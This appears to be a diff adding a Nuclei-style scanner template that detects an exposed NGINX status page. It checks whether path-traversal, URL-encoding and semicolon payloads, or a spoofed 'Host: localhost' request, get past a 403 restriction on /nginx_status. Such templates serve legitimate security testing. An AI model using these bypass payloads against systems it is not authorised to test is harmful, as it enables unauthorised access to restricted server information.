@@ -1,0 +1,75 @@
+id: nginx-status-403-bypass
+name: Nginx Status Page - 403 Bypass
+author: pussycat0x
+severity: low
+description: Detected an NGINX status disclosure and a 403 bypass that allowed unauthorized access to the /nginx_status endpoint.
+tags:
+- nginx
+- status
+- disclosure
+- bypass
+- misconfig
+- vuln
+- nuclei
+references:
+- https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/nginx
+info:
+  cwe-id: CWE-22
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+stop-at-first-match: true
+requests:
+- method: GET
+  path:
+  - /nginx_status
+  redirects: false
+- method: GET
+  path:
+  - /{{paths}}
+  attack: clusterbomb
+  payloads:
+    paths:
+    - ../nginx_status
+    - ./nginx_status
+    - .//nginx_status
+    - ./..;/nginx_status
+    - '%2e%2e/nginx_status'
+    - ./%252e%252e/nginx_status
+    - ./%6e%67%69%6e%78_%73%74%61%74%75%73
+    - ;/nginx_status
+    - ./?/nginx_status
+    - ./nginx_status;
+    - ./nginx_status%20
+    - ./nginx_status/
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains(body, "Active connections:")
+  - type: dsl
+    condition: and
+    dsl:
+    - (status_code_1 == 403)
+- raw:
+  - 'GET /nginx_status HTTP/1.1
+
+    Host: localhost
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains(body, "Active connections:")
+  - type: dsl
+    condition: and
+    dsl:
+    - (status_code_1 == 403)
